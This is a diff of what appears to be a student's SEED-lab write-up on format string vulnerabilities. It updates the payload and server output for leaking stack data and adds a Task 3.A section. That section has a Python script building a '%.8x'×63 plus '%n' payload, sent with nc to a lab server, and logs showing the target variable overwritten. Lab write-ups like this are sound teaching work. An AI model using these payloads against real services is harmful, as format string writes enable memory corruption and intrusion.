@@ -130,9 +130,9 @@ content = bytearray(0x0 for i in range(N))
 
 number  = 0xbfffeeee
 content[0:4]  =  (number).to_bytes(4,byteorder='little')
-s = "%.8x"*180 + "%n"
+s = "%.8x."*180 + "%n"
 fmt  = (s).encode('latin-1')
-content[8:8+len(fmt)] = fmt
+content[4:4+len(fmt)] = fmt
 
 with open('badfile', 'wb') as f:
   f.write(content)
@@ -141,18 +141,18 @@ with open('badfile', 'wb') as f:
 Server Output:
 
 ```bash
-server-10.9.0.5 | ����abcd112233440000100008049db5080e5320080e61c0ffffd5c0ffffd4e8080e62d4080e5000ffffd58808049f7effffd5c0000000000000006408049f47080e5320000005dc000005dcffffd5c0ffffd5c0080e9720000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000005b76c400080e5000080e5000ffffdba808049effffffd5c0000005dc000005dc080e5320000000000000000000000000ffffdc74000000000000000000000000000005dcbfffeeee6463626178382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e2578382e25Got a connection from 10.9.0.1
+server-10.9.0.5 | ����11223344.00001000.08049db5.080e5320.080e61c0.ffb5efb0.ffb5eed8.080e62d4.080e5000.ffb5ef78.08049f7e.ffb5efb0.00000000.00000064.08049f47.080e5320.000005dc.000005dc.ffb5efb0.ffb5efb0.09d27720.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.15a39600.080e5000.080e5000.ffb5f598.08049eff.ffb5efb0.000005dc.000005dc.080e5320.00000000.00000000.00000000.ffb5f664.00000000.00000000.00000000.000005dc.bfffeeee.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e78382e.78382e25.382e252e.2e252e78.252e7838.2e7Got a connection from 10.9.0.1
 server-10.9.0.5 | Starting format
-server-10.9.0.5 | The input buffer's address:    0xffffd5c0
+server-10.9.0.5 | The input buffer's address:    0xffb616d0
 server-10.9.0.5 | The secret message's address:  0x080b4008
 server-10.9.0.5 | The target variable's address: 0x080e5068
 server-10.9.0.5 | Waiting for user input ......
 server-10.9.0.5 | Received 1500 bytes.
-server-10.9.0.5 | Frame Pointer (inside myprintf):      0xffffd4e8
+server-10.9.0.5 | Frame Pointer (inside myprintf):      0xffb615f8
 server-10.9.0.5 | The target variable's value (before): 0x11223344
 ```
 
-We can see the first 4 bytes (`0xbfffeeee`) in the output of the server.
+We can see the first 4 bytes (`0xbfffeeee`) in the output of the server. It is also worth mentioning that the string is in the position 64. This will be very useful in the task 3.A.
 
 The main vulnerability of the server program is that it accepts a format string as an argument without sanitization. The attacker can take advantage of this by writing pass the memory boundaries of the stack with a "`%.8x`" string. This makes the server code susceptible to format string attacks, which can lead to severe consequences such as memory leaks.
 
@@ -214,3 +214,50 @@ server-10.9.0.5 | (^_^)(^_^)  Returned properly (^_^)(^_^)
 ```
 
 Here we can see the secret message ("`@`") being printed by the server.
+
+## Task 3 - Modifying the Server Program’s Memory
+
+### Task 3.A - Change the value to a different value
+
+The number 63 is the exact offset required so that, after processing 63 `%.8x` specifiers (justified in the task 2.A), the next value on the stack corresponds to the address of the target variable we want to modify. This ensures that when the `%n` format specifier is reached, it writes to the correct memory location. The offset is determined by the stack layout and how many values must be skipped for `%n` to reference the intended address.
+
+`build_string.py`:
+
+```py
+import sys
+
+address = 0x080e5068
+address_in_bytes = (address).to_bytes(4,byteorder='little')
+
+payload = address_in_bytes + b"%.8x."*63 + b"%n"
+
+with open('badfile', 'wb') as f:
+  f.write(payload)
+```
+
+Client side:
+
+```bash
+[11/05/25]seed@VM:~/.../attack-code$ vim build_string.py
+[11/05/25]seed@VM:~/.../attack-code$ python3 build_string.py
+[11/05/25]seed@VM:~/.../attack-code$ cat badfile | nc 10.9.0.5 9090
+^C
+```
+
+Server side:
+
+```bash
+server-10.9.0.5 | Got a connection from 10.9.0.1
+server-10.9.0.5 | Starting format
+server-10.9.0.5 | The input buffer's address:    0xffd09040
+server-10.9.0.5 | The secret message's address:  0x080b4008
+server-10.9.0.5 | The target variable's address: 0x080e5068
+server-10.9.0.5 | Waiting for user input ......
+server-10.9.0.5 | Received 321 bytes.
+server-10.9.0.5 | Frame Pointer (inside myprintf):      0xffd08f68
+server-10.9.0.5 | The target variable's value (before): 0x11223344
+server-10.9.0.5 | h11223344.00001000.08049db5.080e5320.080e61c0.ffd09040.ffd08f68.080e62d4.080e5000.ffd09008.08049f7e.ffd09040.00000000.00000064.08049f47.080e5320.0000049b.ffd09181.ffd09040.080e5320.09db6720.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.00000000.51e4ff00.080e5000.080e5000.ffd09628.08049eff.ffd09040.00000141.000005dc.080e5320.00000000.00000000.00000000.ffd096f4.00000000.00000000.00000000.00000141.The target variable's value (after):  0x0000023b
+server-10.9.0.5 | (^_^)(^_^)  Returned properly (^_^)(^_^)
+```
+
+The output line `"The target variable's value (after):  0x0000023b"` confirms that the attack was successful, as the value of the target variable was modified.
